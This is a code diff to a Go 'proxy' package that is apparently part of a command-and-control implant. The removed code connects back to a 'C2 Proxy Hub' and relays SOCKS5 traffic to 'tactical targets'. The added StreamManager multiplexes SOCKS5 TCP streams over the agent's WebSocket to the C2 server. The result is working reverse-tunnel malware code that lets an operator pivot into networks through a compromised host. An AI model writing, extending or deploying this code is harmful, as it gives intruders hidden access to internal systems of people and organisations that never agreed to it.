@@ -1,112 +1,118 @@
 package proxy
 
 import (
-	"fmt"
+	"encoding/base64"
 	"io"
-	"log"
 	"net"
 	"sync"
 	"time"
 )
 
+// SendFunc sends a JSON-serializable control/data message back over the WebSocket.
+type SendFunc func(v interface{}) error
 
-// ProxyInstance represents an active SOCKS5 session
-type ProxyInstance struct {
-	ServerConn net.Conn
-	Active     bool
-	mu         sync.Mutex
+// StreamManager multiplexes SOCKS5 TCP connections over the agent WebSocket.
+type StreamManager struct {
+	mu      sync.Mutex
+	streams map[string]net.Conn
+	send    SendFunc
 }
 
-// StartReverseSocks connects back to the C2 and relays SOCKS5 traffic
-func StartReverseSocks(c2Addr string, agentID string) error {
-	log.Printf("[PROXY] Connecting to C2 Proxy Hub at %s...\n", c2Addr)
-	
-	conn, err := net.Dial("tcp", c2Addr)
-	if err != nil {
-		return fmt.Errorf("failed to connect to C2 proxy: %w", err)
+// NewStreamManager creates a multiplexed SOCKS5 stream manager.
+func NewStreamManager(send SendFunc) *StreamManager {
+	return &StreamManager{
+		streams: make(map[string]net.Conn),
+		send:    send,
 	}
-
-	// Tactical Handshake: Send Agent ID so the hub knows who we are
-	fmt.Fprintf(conn, "AGENT_ID:%s\n", agentID)
-
-	go handleSocksRelay(conn)
-	return nil
 }
 
-func handleSocksRelay(c2Conn net.Conn) {
-	defer c2Conn.Close()
-	
-	for {
-		// 1. Receive SOCKS5 Request from Hub
-		// [VER][CMD][RSV][ATYP][ADDR][PORT]
-		header := make([]byte, 4)
-		if _, err := io.ReadFull(c2Conn, header); err != nil {
-			return
-		}
-
-		if header[0] != 0x05 || header[1] != 0x01 { // Only support CONNECT
-			return
-		}
-
-		// 2. Parse Address
-		var addr string
-		atyp := header[3]
-		switch atyp {
-		case 0x01: // IPv4
-			ip := make([]byte, 4)
-			io.ReadFull(c2Conn, ip)
-			addr = net.IP(ip).String()
-		case 0x03: // Domain
-			lenBuf := make([]byte, 1)
-			io.ReadFull(c2Conn, lenBuf)
-			domain := make([]byte, int(lenBuf[0]))
-			io.ReadFull(c2Conn, domain)
-			addr = string(domain)
-		}
-
-		portBuf := make([]byte, 2)
-		io.ReadFull(c2Conn, portBuf)
-		port := int(portBuf[0])<<8 | int(portBuf[1])
-
-		targetAddr := net.JoinHostPort(addr, fmt.Sprintf("%d", port))
-
-		log.Printf("[PROXY] Dialing tactical target: %s\n", targetAddr)
-
-		// 3. Dial Target
-		targetConn, err := net.DialTimeout("tcp", targetAddr, 10*time.Second)
+// Open dials the requested target address and begins streaming bytes back over WS.
+func (m *StreamManager) Open(streamID, addr string) {
+	go func() {
+		conn, err := net.DialTimeout("tcp", addr, 10*time.Second)
 		if err != nil {
-			log.Printf("[PROXY] Target unreachable: %v\n", err)
-			c2Conn.Write([]byte{0x05, 0x03, 0x00, 0x01, 0, 0, 0, 0, 0, 0})
-			continue
+			_ = m.send(map[string]interface{}{
+				"type":      "socks_opened",
+				"stream_id": streamID,
+				"ok":        false,
+				"error":     err.Error(),
+			})
+			return
 		}
 
-		// 4. Success Response
-		c2Conn.Write([]byte{0x05, 0x00, 0x00, 0x01, 0, 0, 0, 0, 0, 0})
+		m.mu.Lock()
+		m.streams[streamID] = conn
+		m.mu.Unlock()
 
-		// 5. Relay
-		log.Printf("[PROXY] Tunneling stream for %s\n", targetAddr)
-		relay(c2Conn, targetConn)
-		targetConn.Close()
+		_ = m.send(map[string]interface{}{
+			"type":      "socks_opened",
+			"stream_id": streamID,
+			"ok":        true,
+		})
+
+		buf := make([]byte, 16384)
+		for {
+			n, readErr := conn.Read(buf)
+			if n > 0 {
+				_ = m.send(map[string]interface{}{
+					"type":      "socks_data",
+					"stream_id": streamID,
+					"data":      base64.StdEncoding.EncodeToString(buf[:n]),
+				})
+			}
+			if readErr != nil {
+				break
+			}
+		}
+
+		m.Close(streamID)
+		_ = m.send(map[string]interface{}{
+			"type":      "socks_close",
+			"stream_id": streamID,
+		})
+	}()
+}
+
+// Write forwards decoded bytes from the C2 server into the target TCP connection.
+func (m *StreamManager) Write(streamID, dataB64 string) {
+	m.mu.Lock()
+	conn := m.streams[streamID]
+	m.mu.Unlock()
+	if conn == nil {
+		return
+	}
+	raw, err := base64.StdEncoding.DecodeString(dataB64)
+	if err != nil {
+		return
+	}
+	_, _ = conn.Write(raw)
+}
+
+// Close closes and removes a single stream.
+func (m *StreamManager) Close(streamID string) {
+	m.mu.Lock()
+	conn := m.streams[streamID]
+	if conn != nil {
+		delete(m.streams, streamID)
+	}
+	m.mu.Unlock()
+	if conn != nil {
+		_ = conn.Close()
 	}
 }
 
-
-// Relays data between two connections
-func relay(left, right net.Conn) {
-	var wg sync.WaitGroup
-	wg.Add(2)
-	
-	go func() {
-		defer wg.Done()
-		io.Copy(left, right)
-		left.(*net.TCPConn).CloseWrite()
-	}()
-	
-	go func() {
-		defer wg.Done()
-		io.Copy(right, left)
-		right.(*net.TCPConn).CloseWrite()
-	}()
-	
-	wg.Wait()
+// CloseAll closes all active SOCKS5 streams.
+func (m *StreamManager) CloseAll() {
+	m.mu.Lock()
+	conns := make([]net.Conn, 0, len(m.streams))
+	for id, c := range m.streams {
+		conns = append(conns, c)
+		delete(m.streams, id)
+	}
+	m.mu.Unlock()
+	for _, c := range conns {
+		_ = c.Close()
+	}
 }
+
+var _ = io.EOF
